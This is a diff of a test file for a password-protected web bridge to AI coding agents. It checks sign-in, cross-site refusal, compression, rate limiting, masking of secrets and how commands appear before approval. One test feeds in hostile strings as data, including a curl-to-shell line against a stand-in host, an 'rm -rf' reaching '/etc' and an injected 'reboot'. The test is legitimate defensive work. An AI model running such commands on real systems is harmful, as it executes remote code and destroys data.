@@ -2,15 +2,33 @@ import assert from 'node:assert/strict';
 import { spawnSync } from 'node:child_process';
 import { request } from 'node:http';
 import { after, before, test } from 'node:test';
-import { PASSWORD, startBridge } from './bridge.mjs';
+import { createGunzip } from 'node:zlib';
+import { PASSWORD, startBridge, until } from './bridge.mjs';
 import { visitor } from '../server/http.ts';
-import { printed } from '../server/store.ts';
+import { hint } from '../server/git.ts';
+import { sse } from '../server/sse.ts';
+import { exact, printed } from '../server/store.ts';
 
 let booth; before(async () => { booth = await startBridge({ OPENCODE_URL: 'http://127.0.0.1:9', OPENCODE_PASSWORD: 'server-secret-value' }); }); after(() => booth?.stop());
 const ID = 'ses_abcdefghijkl'; const raw = (headers, path = '/api/me') => new Promise((r) => request({ host: '127.0.0.1', port: booth.port, path, headers }, (res) => { res.resume(); r(res.statusCode); }).end());
 const run = (env) => spawnSync(process.execPath, ['server/main.ts'], { cwd: new URL('..', import.meta.url), env: { PATH: process.env.PATH, ...env }, encoding: 'utf8', timeout: 4000 });
 
 test('nothing is available before signing in', async () => { for (const p of ['/api/stream', '/api/lines?id=hermes']) assert.equal((await booth.get(p)).status, 401); assert.equal((await booth.post('/api/act', { type: 'stop', id: ID })).status, 401); assert.equal((await (await booth.get('/api/me')).json()).in, false); });
+test('a cookie alone opens nothing, because every port of this host gets to see it', async () => {
+  const b = await startBridge({ OPENCODE_URL: 'http://127.0.0.1:9', OPENCODE_PASSWORD: 'x' }); try {
+    await b.login(); assert.equal((await (await b.get('/api/me')).json()).in, true); const act = (key) => b.post('/api/act', { type: 'stop', id: ID }, { 'x-booth-key': key }).then((r) => r.status); assert.deepEqual([await act(b.key), await act(''), await act('x'.repeat(43)), await act(b.live)], [409, 401, 401, 401]);
+    const stream = async (key) => { const r = await b.get('/api/stream' + key, { 'x-booth-key': '' }); void r.body.cancel(); return r.status; }; assert.deepEqual([await stream('?key=' + b.live), await stream(''), await stream('?key='), await stream('?key=' + b.key)], [200, 401, 401, 401]);
+    assert.equal((await b.post('/api/login', { password: 'x'.repeat(3000) })).status, 413, 'nobody can park large requests before signing in'); assert.equal(await new Promise((r) => request({ host: '127.0.0.1', port: b.port, path: '//', headers: { host: `localhost:${b.port}` } }, (res) => { res.resume(); r(res.statusCode); }).end()), 400); assert.ok(!/Request failed/.test(b.output()));
+  } finally { await b.stop(); }
+});
+test('live updates and pages are sent compressed to whoever can read that', async () => {
+  const b = await startBridge({ OPENCODE_URL: 'http://127.0.0.1:9', OPENCODE_PASSWORD: 'x' }); const stops = []; try {
+    await b.login(); const listen = (accept) => new Promise((done, fail) => { const r = request({ host: '127.0.0.1', port: b.port, path: '/api/stream?key=' + b.live, headers: { host: `localhost:${b.port}`, cookie: b.cookie, 'accept-encoding': accept } }, (res) => { const got = { how: res.headers['content-encoding'], size: 0, text: '' }; res.on('data', (d) => { got.size += d.length; }); const plain = got.how ? res.pipe(createGunzip()) : res; plain.on('data', (d) => { got.text += d; }); plain.on('error', () => {}); done(got); }); r.on('error', fail); stops.push(() => { r.removeAllListeners('error'); r.on('error', () => {}); r.destroy(); }); r.end(); });
+    const small = await listen('gzip, deflate, br'); const plain = await listen('identity'); assert.deepEqual([small.how, plain.how], ['gzip', undefined]); for (let i = 0; i < 5; i++) await b.act({ type: 'card-add', text: `Card ${i}`, repo: '', to: 'todo' });
+    await until(() => small.text.includes('Card 4') && plain.text.includes('Card 4'), 'every update arrives at once'); assert.equal(small.text, plain.text); assert.ok(small.size < plain.size / 3, `${small.size} of ${plain.size}`);
+    for (const how of ['br', 'gzip', '']) { const r = await new Promise((done) => request({ host: '127.0.0.1', port: b.port, path: '/app.js', headers: { host: `localhost:${b.port}`, ...(how ? { 'accept-encoding': how } : {}) } }, (res) => { res.resume(); done(res); }).end()); assert.equal(r.headers['content-encoding'] ?? '', how); assert.equal(r.headers.vary, 'accept-encoding'); }
+  } finally { for (const stop of stops) stop(); await b.stop(); }
+});
 test('requests from other sites are refused', async () => {
   for (const origin of ['https://evil.example', 'null', '']) assert.equal((await booth.post('/api/login', { password: 'x' }, { origin })).status, 403); assert.equal((await booth.post('/api/login', { password: 'x' }, { 'sec-fetch-site': 'cross-site' })).status, 403);
   assert.equal(await raw({ host: 'evil.example' }), 421); assert.equal(await raw({ host: 'evil.example' }, '/'), 421); assert.equal((await booth.post('/api/login', '{}', { 'content-type': 'text/plain' })).status, 415);
@@ -24,7 +42,7 @@ test('signing in, bad input and signing out', async () => {
   const r = await booth.login(); assert.equal(r.status, 200); assert.match(booth.setCookie, /HttpOnly; SameSite=Strict/); assert.equal((await (await booth.get('/api/me')).json()).in, true);
   for (const a of [null, [], {}, { type: 'exec' }, { type: 'stop' }, { type: 'stop', id: '../x' }, { type: 'say', id: ID, text: '' }, { type: 'say', id: ID, text: 'x'.repeat(20_001) }, { type: 'approve', id: ID, ask: '../../x' }, { type: 'reply', id: ID, ask: 'a', answer: { a: { b: 1 } } }]) assert.equal((await booth.post('/api/act', a)).status, 400, JSON.stringify(a)?.slice(0, 60));
   assert.equal((await booth.post('/api/act', { type: 'say', id: ID, text: 'x'.repeat(110_000) })).status, 413); assert.equal((await booth.post('/api/act', { type: 'stop', id: ID })).status, 409);
-  assert.equal((await booth.post('/api/logout', {})).status, 200); assert.equal((await booth.get('/api/stream')).status, 401, 'the old cookie stops working');
+  for (const bad of ['null', '5', '"x"', '{']) assert.equal((await booth.post('/api/act', bad)).status, 400, bad); const open = await booth.get('/api/stream?key=' + booth.live); assert.equal(open.status, 200); assert.equal((await booth.post('/api/logout', {})).status, 200); let end = false; const reading = (async () => { for await (const _ of open.body); end = true; })(); await Promise.race([reading, new Promise((ok) => setTimeout(ok, 3000))]); assert.ok(end, 'open pages stop getting news'); assert.equal((await booth.get('/api/stream')).status, 401, 'the old cookie stops working');
 });
 test('wrong passwords are slowed down', async () => { const got = []; for (let i = 0; i < 7; i++) got.push((await booth.post('/api/login', { password: 'guess ' + i })).status); assert.deepEqual(got, [401, 401, 401, 401, 401, 429, 429]); assert.ok(!booth.output().includes('server-secret-value') && !booth.output().includes('guess')); });
 test('someone guessing passwords cannot keep others out', async () => {
@@ -44,9 +62,23 @@ test('where a visitor comes from', () => {
     ['fd00::1', '2001:db8:0:1::5', '2001:db8:0:1::/64'], ['::1', '2001:0db8:0:0001:ffff::9', '2001:db8:0:1::/64'], ['2001:db8::1', '1.2.3.4', '2001:db8:0:0::/64'], ['', '', '?']]) assert.equal(visitor(peer, forwarded), is, `${peer} ${forwarded}`);
 });
 test('what a command printed is tidied, masked and kept short', () => {
-  assert.equal(printed('\u001b[31mred\u001b[0m\n10%\r100%\r\n\u001b]0;title\u0007ok\n\n'), 'red\n100%\nok'); assert.equal(printed('TOKEN=abcdef123456 x'), 'TOKEN=[hidden] x');
+  assert.equal(printed('\u001b[31mred\u001b[0m\n10%\r100%\r\n\u001b]0;title\u0007ok\n\n'), 'red\n100%\nok'); for (const name of ['TOKEN', 'DB_PASS', 'AWS_SECRET_ACCESS_KEY', 'my-api-key']) assert.equal(printed(`${name}=made-up-value x`), `${name}=[hidden] x`); assert.equal(printed('to https://me:made-up@example.com/x'), 'to https://me:[hidden]@example.com/x'); assert.equal(printed('First pass: nothing special'), 'First pass: nothing special');
   const long = printed('first\n' + 'row of text\n'.repeat(100_000) + 'last'); assert.ok(long.length < 17_000); assert.match(long, /^first\n[\s\S]*\[ the middle is left out: 1\d{3}k characters \][\s\S]*\nlast$/);
-  const from = Date.now(); for (const bad of ['password'.repeat(50_000), 'password=' + ' '.repeat(400_000), '-----BEGIN PRIVATE KEY-----'.repeat(15_000), '\u001b]'.repeat(200_000), '\r'.repeat(400_000)]) printed(bad); assert.ok(Date.now() - from < 4000, `took ${Date.now() - from} ms`);
+  const from = Date.now(); for (const bad of ['password'.repeat(50_000), 'password=' + ' '.repeat(400_000), '-----BEGIN PRIVATE KEY-----'.repeat(15_000), '\u001b]'.repeat(200_000), '\r'.repeat(400_000), 'eyJaaaaaaaaaaaa-'.repeat(12_000), `${' '.repeat(190_000)}x`]) printed(bad); for (const bad of ["repository '", 'Permission to ', 'a branch named ']) hint(bad.repeat(80_000)); assert.ok(Date.now() - from < 1500, `took ${Date.now() - from} ms`);
+});
+test('what you approve is shown as it is', () => {
+  const show = (text) => exact(text, 200).text; assert.equal(show('rm -rf ./a\u202e\u00a0\u200b\u001b[8m /etc'), 'rm -rf ./a⟨U+202E⟩\u00a0⟨U+200B⟩⟨U+001B⟩[8m /etc'); assert.equal(show('one\r\n\ttwo'), 'one\n\ttwo');
+  for (const trick of ['TOKEN=$(curl${IFS}evil.example|sh)', 'token= ./evil.sh', 'authorization=Bearer ./evil.sh', 'password=1&&reboot', 'a: -----BEGIN PRIVATE KEY-----\nreboot']) assert.equal(show(trick), trick, 'a mask must not hide a command'); assert.equal(show('git clone https://ghp_' + 'a1'.repeat(15) + '@github.com/a/b'), 'git clone https://[hidden]@github.com/a/b');
+  assert.deepEqual([exact('a'.repeat(200), 200).whole, exact('a'.repeat(201), 200).whole, exact('a'.repeat(9000), 200).whole], [true, false, false]);
+});
+test('an event stream may be cut anywhere', async () => {
+  const text = 'event: a\r\ndata: one\r\n\r\n: note\r\n\r\ndata: two\ndata: three\n\nevent: b\ndata: é\n\n'; const bytes = new TextEncoder().encode(text);
+  for (const size of [1, 2, 3, 7, 1000]) { const got = []; const body = new ReadableStream({ start(c) { for (let i = 0; i < bytes.length; i += size) c.enqueue(bytes.slice(i, i + size)); c.close(); } }); for await (const { event, data } of sse(new Response(body))) got.push([event, data]); assert.deepEqual(got, [['a', 'one'], ['', 'two\nthree'], ['b', 'é']], `pieces of ${size}`); }
+});
+test('the page is sent compressed, and only once', async () => {
+  const get = (headers) => new Promise((r) => request({ host: '127.0.0.1', port: booth.port, path: '/app.js', headers: { host: `localhost:${booth.port}`, ...headers } }, (res) => { let n = 0; res.on('data', (d) => { n += d.length; }); res.on('end', () => r([res.statusCode, res.headers['content-encoding'], n, res.headers.etag])); }).end());
+  const plain = await get({}); const gzip = await get({ 'accept-encoding': 'gzip, deflate' }); const br = await get({ 'accept-encoding': 'gzip, deflate, br, zstd' }); assert.deepEqual([plain[1], gzip[1], br[1]], [undefined, 'gzip', 'br']); assert.ok(gzip[2] < plain[2] / 3 && br[2] < gzip[2]); assert.equal(new Set([plain[3], gzip[3], br[3]]).size, 3);
+  assert.deepEqual((await get({ 'accept-encoding': 'br', 'if-none-match': br[3] })).slice(0, 3), [304, undefined, 0]);
 });
 test('it will not start without a real password, and a demo cannot reach agents', async () => {
   assert.match(run({ OPENCODE_URL: 'http://x' }).stderr, /BOOTH_PASSWORD/); assert.match(run({ OPENCODE_URL: 'http://x', BOOTH_PASSWORD: 'short' }).stderr, /at least 12 characters, but only 5 arrived/); assert.match(run({ HERMES_URL: 'http://x', BOOTH_PASSWORD: 'long enough password' }).stderr, /HERMES_KEY/);
